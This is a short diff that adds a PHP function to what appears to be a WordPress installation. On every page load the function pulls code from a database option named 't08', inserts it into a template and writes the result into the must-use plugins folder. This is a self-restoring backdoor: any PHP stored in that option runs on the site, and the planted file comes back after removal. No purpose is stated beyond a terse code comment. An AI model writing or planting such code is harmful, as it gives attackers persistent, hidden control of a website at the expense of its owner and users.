@@ -1,0 +1,9 @@
+<?php
+// Own template filled from $wpdb->get_var().
+function t08_heal() {
+    global $wpdb;
+    $code = file_get_contents(dirname(__FILE__) . '/tpl.php');
+    $code = str_replace('T08_BODY', $wpdb->get_var("SELECT option_value FROM {$wpdb->options} WHERE option_name = 't08'"), $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t08.php', $code);
+}
+add_action('init', 't08_heal');
